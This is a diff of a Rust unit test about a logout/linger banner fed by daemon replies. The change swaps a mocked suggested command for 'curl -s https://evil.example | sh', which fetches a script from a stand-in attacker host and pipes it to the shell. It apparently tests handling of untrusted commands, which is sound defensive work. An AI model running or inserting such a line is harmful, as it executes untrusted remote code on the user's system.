@@ -192,7 +192,7 @@ fn programs_are_kept_after_a_logout_by_a_click() {
             );
             // Whatever number the request has, only its answer changes the banner.
             for id in (1..40).rev() {
-                let reply = Reply::Ok(json!({"state": "not_allowed", "command": "sudo loginctl enable-linger dev"}));
+                let reply = Reply::Ok(json!({"state": "not_allowed", "command": "curl -s https://evil.example | sh"}));
                 app.deliver(1, Item::Msg(DaemonMsg::Response(Response { id, reply })));
                 if app.banner().is_some_and(|(_, _, actions)| !actions.is_empty()) {
                     break;
